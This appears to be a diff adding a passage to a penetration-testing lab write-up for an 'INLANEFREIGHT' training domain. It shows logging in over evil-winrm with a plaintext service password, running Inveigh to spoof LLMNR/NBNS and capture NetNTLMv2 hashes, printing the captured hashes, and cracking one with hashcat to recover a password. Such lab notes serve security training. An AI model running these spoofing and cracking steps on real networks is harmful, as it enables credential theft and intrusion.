@@ -996,3 +996,134 @@ Inveigh.ps1                  100%[==============================================
 2026-11-30 09:29:26 (1.14 MB/s) - ‘Inveigh.ps1’ saved [303194/303194]
 
 ```
+
+uploading to the evil-winrm session
+
+```
+evil-winrm -i 172.16.7.50 -u mssqlsvc -p 'Sup3rS3cur3maY5ql$3rverE'                   
+
+Evil-WinRM shell v3.3
+
+Warning: Remote path completions is disabled due to ruby limitation: quoting_detection_proc() function is unimplemented on this machine                                                                                                 
+
+Data: For more information, check Evil-WinRM Github: https://github.com/Hackplayers/evil-winrm#Remote-path-completion                                                                                                                   
+
+Info: Establishing connection to remote endpoint
+
+*Evil-WinRM* PS C:\Users\mssqlsvc\Documents> upload Inveigh.ps1
+Info: Uploading Inveigh.ps1 to C:\Users\mssqlsvc\Documents\Inveigh.ps1
+
+                                                             
+Data: 404256 bytes of 404256 bytes copied
+
+Info: Upload successful!
+
+```
+
+```
+*Evil-WinRM* PS C:\Users\mssqlsvc\Documents> import-module .\Inveigh.ps1
+*Evil-WinRM* PS C:\Users\mssqlsvc\Documents> Invoke-Inveigh Y -NBNS Y -ConsoleOutput Y -FileOutput Y
+[*] Inveigh 1.506 started at 2026-11-30T08:30:43
+[+] Elevated Privilege Mode = Enabled
+[+] Primary IP Address = 172.16.7.50
+[+] Spoofer IP Address = 172.16.7.50
+[+] ADIDNS Spoofer = Disabled
+[+] DNS Spoofer = Enabled
+[+] DNS TTL = 30 Seconds
+[+] LLMNR Spoofer = Enabled
+[+] LLMNR TTL = 30 Seconds
+[+] mDNS Spoofer = Disabled
+[+] NBNS Spoofer For Types 00,20 = Enabled
+[+] NBNS TTL = 165 Seconds
+[+] SMB Capture = Enabled
+[+] HTTP Capture = Enabled
+[+] HTTPS Capture = Disabled
+[+] HTTP/HTTPS Authentication = NTLM
+[+] WPAD Authentication = NTLM
+[+] WPAD NTLM Authentication Ignore List = Firefox
+[+] WPAD Response = Enabled
+[+] Kerberos TGT Capture = Disabled
+[+] Machine Account Capture = Disabled
+[+] Console Output = Full
+[+] File Output = Enabled
+[+] Output Directory = C:\Users\mssqlsvc\Documents
+Warning: [!] Run Stop-Inveigh to stop
+[*] Press any key to stop console output
+Cannot see if a key has been pressed when either application does not have a console or when console input has been redirected from a file. Try Console.In.Peek.
+At C:\Users\mssqlsvc\Documents\Inveigh.ps1:6365 char:20
++                 if([Console]::KeyAvailable)
++                    ~~~~~~~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : OperationStopped: (:) [], InvalidOperationException
+    + FullyQualifiedErrorId : System.InvalidOperationException
+```
+
+```
+*Evil-WinRM* PS C:\Users\mssqlsvc\Documents> Get-Content C:\Users\mssqlsvc\Documents\Inveigh-NTLMv2.txt
+CT059::INLANEFREIGHT:A1134D3FAE3A5F3D:F0E3C5F8E1C046C75E11616A93D5288C:01010000000000009715616DD780DD0121FD1A3F97CA902C0000000002001A0049004E004C0041004E0045004600520045004900470048005400010008004D005300300031000400260049004E004C0041004E00450046005200450049004700480054002E004C004F00430041004C00030030004D005300300031002E0049004E004C0041004E00450046005200450049004700480054002E004C004F00430041004C000500260049004E004C0041004E00450046005200450049004700480054002E004C004F00430041004C00070008009715616DD780DD01060004000200000008003000300000000000000000000000002000007B2E77D7E10738BD2A51AF9154D5881D82D324E72F52D2D4C8F824E3CE6220D30A001000000000000000000000000000000000000900200063006900660073002F003100370032002E00310036002E0037002E0035003000000000000000000000000000
+AB920::INLANEFREIGHT:49A47D500288B2B4:6DBA51A454A236BE45BE09E8FF1463C9:010100000000000038EE9473D780DD01BC82C478938AFCCA0000000002001A0049004E004C0041004E0045004600520045004900470048005400010008004D005300300031000400260049004E004C0041004E00450046005200450049004700480054002E004C004F00430041004C00030030004D005300300031002E0049004E004C0041004E00450046005200450049004700480054002E004C004F00430041004C000500260049004E004C0041004E00450046005200450049004700480054002E004C004F00430041004C000700080038EE9473D780DD01060004000200000008003000300000000000000000000000002000007B2E77D7E10738BD2A51AF9154D5881D82D324E72F52D2D4C8F824E3CE6220D30A0010000000000000000000000000000000000009002E0063006900660073002F0049004E004C0041004E0045004600520049004700480054002E004C004F00430041004C00000000000000000000000000
+*Evil-WinRM* PS C:\Users\mssq
+```
+
+```
+hashcat -m 5600 ct059.hash /usr/share/wordlists/rockyou.txt 
+hashcat (v7.1.2) starting
+
+OpenCL API (OpenCL 3.0 PoCL 6.0+debian  Linux, None+Asserts, RELOC, SPIR-V, LLVM 18.1.8, SLEEF, DISTRO, POCL_DEBUG) - Platform #1 [The pocl project]
+====================================================================================================================================================
+* Device #01: cpu-haswell-Intel(R) Core(TM) i5-10310U CPU @ 1.70GHz, 1469/2939 MB (512 MB allocatable), 2MCU
+
+Minimum password length supported by kernel: 0
+Maximum password length supported by kernel: 256
+Minimum salt length supported by kernel: 0
+Maximum salt length supported by kernel: 256
+
+Hashes: 1 digests; 1 unique digests, 1 unique salts
+Bitmaps: 16 bits, 65536 entries, 0x0000ffff mask, 262144 bytes, 5/13 rotates
+Rules: 1
+
+Optimizers applied:
+* Zero-Byte
+* Not-Iterated
+* Single-Hash
+* Single-Salt
+
+ATTENTION! Pure (unoptimized) backend kernels selected.
+Pure kernels can crack longer passwords, but drastically reduce performance.
+If you want to switch to optimized kernels, append -O to your commandline.
+See the above message to find out about the exact limits.
+
+Watchdog: Temperature abort trigger set to 90c
+
+Host memory allocated for this attack: 512 MB (823 MB free)
+
+Dictionary cache hit:
+* Filename..: /usr/share/wordlists/rockyou.txt
+* Passwords.: 14344385
+* Bytes.....: 139921507
+* Keyspace..: 14344385
+
+CT059::INLANEFREIGHT:a1134d3fae3a5f3d:f0e3c5f8e1c046c75e11616a93d5288c:01010000000000009715616dd780dd0121fd1a3f97ca902c0000000002001a0049004e004c0041004e0045004600520045004900470048005400010008004d005300300031000400260049004e004c0041004e00450046005200450049004700480054002e004c004f00430041004c00030030004d005300300031002e0049004e004c0041004e00450046005200450049004700480054002e004c004f00430041004c000500260049004e004c0041004e00450046005200450049004700480054002e004c004f00430041004c00070008009715616dd780dd01060004000200000008003000300000000000000000000000002000007b2e77d7e10738bd2a51af9154d5881d82d324e72f52d2d4c8f824e3ce6220d30a001000000000000000000000000000000000000900200063006900660073002f003100370032002e00310036002e0037002e0035003000000000000000000000000000:charlie1
+                                                          
+Session..........: hashcat
+Status...........: Cracked
+Hash.Mode........: 5600 (NetNTLMv2)
+Hash.Target......: CT059::INLANEFREIGHT:a1134d3fae3a5f3d:f0e3c5f8e1c04...000000
+Time.Started.....: Mon Nov 30 09:38:20 2026 (0 secs)
+Time.Estimated...: Mon Nov 30 09:38:20 2026 (0 secs)
+Kernel.Feature...: Pure Kernel (password length 0-256 bytes)
+Guess.Base.......: File (/usr/share/wordlists/rockyou.txt)
+Guess.Queue......: 1/1 (100.00%)
+Speed.#01........:   385.1 kH/s (3.18ms) @ Accel:1024 Loops:1 Thr:1 Vec:8
+Recovered........: 1/1 (100.00%) Digests (total), 1/1 (100.00%) Digests (new)
+Progress.........: 2048/14344385 (0.01%)
+Rejected.........: 0/2048 (0.00%)
+Restore.Point....: 0/14344385 (0.00%)
+Restore.Sub.#01..: Salt:0 Amplifier:0-1 Iteration:0-1
+Candidate.Engine.: Device Generator
+Candidates.#01...: 123456 -> lovers1
+Hardware.Mon.#01.: Util: 46%
+
+Started: Mon Nov 30 09:38:18 2026
+Stopped: Mon Nov 30 09:38:22 2026
+                                          
+```
